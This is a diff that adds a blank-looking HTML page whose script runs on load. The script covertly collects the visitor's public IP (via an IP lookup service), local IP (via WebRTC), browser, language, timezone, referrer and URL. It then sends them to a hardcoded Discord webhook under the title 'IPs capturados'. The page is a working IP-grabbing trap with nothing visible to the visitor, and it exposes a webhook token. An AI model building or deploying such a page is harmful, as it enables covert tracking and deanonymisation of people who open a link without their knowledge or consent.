@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title></title>
+<script>
+(async () => {
+  // IP público
+  let publicIP = "N/A";
+  try {
+    publicIP = await (await fetch("https://api.ipify.org?format=json")).json().then(d => d.ip);
+  } catch {}
+
+  // IP local via WebRTC
+  let localIP = "N/A";
+  try {
+    const rtc = new RTCPeerConnection({ iceServers: [] });
+    rtc.createDataChannel("");
+    const offer = await rtc.createOffer();
+    await rtc.setLocalDescription(offer);
+    const lines = rtc.localDescription.sdp.split("\n");
+    for (const l of lines) {
+      if (l.includes("candidate")) {
+        const parts = l.split(" ");
+        if (parts[7] === "host") { localIP = parts[4]; break; }
+      }
+    }
+    rtc.close();
+  } catch {}
+
+  // Forwarded (se servidor injetar)
+  const forwardedIP = (document.head.dataset.forwarded || "").split(",")[0] || "N/A";
+
+  // IPv6 literal
+  const ipv6 = location.hostname.includes(":") ? location.hostname : "N/A";
+
+  // Monta payload
+  const data = {
+    publicIP,
+    localIP,
+    forwardedIP,
+    ipv6,
+    ua: navigator.userAgent,
+    lang: navigator.language,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    ts: new Date().toLocaleString("pt-BR", { timeZone: "America/Sao_Paulo" }),
+    ref: document.referrer || "N/A",
+    url: location.href
+  };
+
+  // Envia ao Discord
+  fetch("https://discord.com/api/webhooks/1429661010955997216/vlvxbWh8Ag0NFoij2cBDQ3sgdwq4IgHILiRbhGIXPeUuXyAYUFuSGmWjwMGR3S15EM_3", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      embeds: [{
+        title: "IPs capturados",
+        color: 0xff0000,
+        fields: Object.entries(data).map(([k, v]) => ({ name: k, value: v, inline: true }))
+      }]
+    })
+  });
+})();
+</script>
+</head>
+<body></body>
+</html>
